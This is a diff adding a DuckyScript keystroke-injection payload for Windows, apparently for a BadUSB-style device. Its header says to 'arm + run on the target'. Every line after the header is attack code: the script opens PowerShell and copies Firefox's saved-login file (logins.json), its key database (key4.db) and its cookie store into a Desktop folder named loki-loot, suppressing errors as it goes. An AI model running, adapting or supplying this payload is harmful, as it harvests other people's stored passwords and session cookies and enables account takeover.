@@ -1,0 +1,16 @@
+REM TITLE: Copies Firefox logins.json, key4.db and cookies.sqlite to Desktop\loki-loot
+REM OS: Windows 10/11
+REM RISK: medium - copies local data
+REM REQUIRES: PowerShell
+REM USAGE: arm + run on the target
+DELAY 700
+GUI r
+DELAY 800
+STRING powershell -NoP
+ENTER
+DELAY 1800
+STRINGLN New-Item -ItemType Directory -Force "$env:USERPROFILE\Desktop\loki-loot" | Out-Null
+STRINGLN Copy-Item "$env:APPDATA\Mozilla\Firefox\Profiles\*\logins.json" "$env:USERPROFILE\Desktop\loki-loot" -Force -ErrorAction SilentlyContinue
+STRINGLN Copy-Item "$env:APPDATA\Mozilla\Firefox\Profiles\*\key4.db" "$env:USERPROFILE\Desktop\loki-loot" -Force -ErrorAction SilentlyContinue
+STRINGLN Copy-Item "$env:APPDATA\Mozilla\Firefox\Profiles\*\cookies.sqlite" "$env:USERPROFILE\Desktop\loki-loot" -Force -ErrorAction SilentlyContinue
+STRINGLN explorer "$env:USERPROFILE\Desktop\loki-loot"
